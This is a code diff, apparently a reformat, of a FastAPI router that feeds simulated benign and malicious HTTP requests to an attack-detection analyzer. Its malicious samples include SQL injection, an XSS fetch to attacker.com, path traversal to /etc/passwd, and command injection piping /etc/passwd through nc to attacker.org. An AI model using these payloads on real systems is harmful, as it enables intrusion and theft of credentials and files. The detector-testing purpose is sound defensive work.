@@ -1,5 +1,6 @@
 import asyncio
 import random
+
 from fastapi import APIRouter
 
 from api.models.schemas import RequestData
@@ -19,11 +20,24 @@ BENIGN_SAMPLES = [
 ]
 
 MALICIOUS_SAMPLES = [
-    {"method": "POST", "path": "/app/search", "request_body": "query=admin' UNION SELECT 1, username, password FROM users--"},
-    {"method": "POST", "path": "/app/comment", "request_body": "query=<script>fetch('http://attacker.com/steal')</script>"},
+    {
+        "method": "POST",
+        "path": "/app/search",
+        "request_body": "query=admin' UNION SELECT 1, username, password FROM users--",
+    },
+    {
+        "method": "POST",
+        "path": "/app/comment",
+        "request_body": "query=<script>fetch('http://attacker.com/steal')</script>",
+    },
     {"method": "GET", "path": "/app/download", "request_body": "file=../../../../etc/passwd"},
-    {"method": "POST", "path": "/app/system/ping", "request_body": "target=127.0.0.1; cat /etc/passwd | nc attacker.org 1337"},
+    {
+        "method": "POST",
+        "path": "/app/system/ping",
+        "request_body": "target=127.0.0.1; cat /etc/passwd | nc attacker.org 1337",
+    },
 ]
+
 
 async def run_simulation_loop():
     global is_simulating
@@ -34,15 +48,13 @@ async def run_simulation_loop():
             sample = random.choice(MALICIOUS_SAMPLES) if is_attack else random.choice(BENIGN_SAMPLES)
 
             req = RequestData(
-                method=sample["method"],
-                path=sample["path"],
-                protocol="HTTP/1.1",
-                request_body=sample["request_body"]
+                method=sample["method"], path=sample["path"], protocol="HTTP/1.1", request_body=sample["request_body"]
             )
 
             await analyze(req)
         except Exception:
             await asyncio.sleep(1)
+
 
 @router.post("/simulate/start")
 async def start_simulation():
@@ -52,6 +64,7 @@ async def start_simulation():
         simulation_task = asyncio.create_task(run_simulation_loop())
     return {"status": "active", "message": "Traffic simulator running."}
 
+
 @router.post("/simulate/stop")
 async def stop_simulation():
     global is_simulating, simulation_task
@@ -60,6 +73,7 @@ async def stop_simulation():
         simulation_task.cancel()
         simulation_task = None
     return {"status": "stopped", "message": "Traffic simulator stopped."}
+
 
 @router.get("/simulate/status")
 async def simulation_status():
